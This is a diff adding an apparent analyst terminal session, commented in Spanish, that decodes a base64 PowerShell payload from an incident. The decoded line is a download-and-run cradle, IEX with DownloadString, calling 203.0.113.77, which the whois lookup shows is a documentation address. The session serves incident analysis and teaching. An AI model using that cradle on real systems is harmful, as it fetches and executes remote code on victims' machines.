@@ -1,0 +1,9 @@
+analista@soc-ws: ~/casos/INC-2026-0412
+bash
+$ B64='SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBi…'
+$ echo "$B64" | base64 -d | iconv -f UTF-16LE -t UTF-8
+[[rojo:IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.77/a.ps1')]]
+$ # IEX = Invoke-Expression: ejecuta en memoria lo que descarga
+$ whois 203.0.113.77 | grep -i -E 'netname|descr'
+NetName:        [[amarillo:TEST-NET-3]]
+descr:          Documentation address block (RFC 5737)
